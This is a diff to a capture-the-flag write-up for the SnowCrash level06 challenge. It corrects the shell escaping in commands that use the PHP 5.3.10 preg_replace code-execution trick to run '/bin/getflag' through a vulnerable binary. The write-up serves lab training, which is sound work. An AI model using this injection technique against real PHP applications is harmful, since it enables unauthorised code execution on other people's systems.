@@ -34,7 +34,7 @@ as we're running on php version 5.3.10 we can use the preg_replace() exploit
 
 ```shell
 level06@SnowCrash:~$ touch /tmp/regex.txt
-level06@SnowCrash:~$ echo [x $z] > /tmp/regex.txt
+level06@SnowCrash:~$ echo [x \$z] > /tmp/regex.txt
 level06@SnowCrash:~$ ./level06 /tmp/regex.txt "`/bin/getflag`"
 ```
 
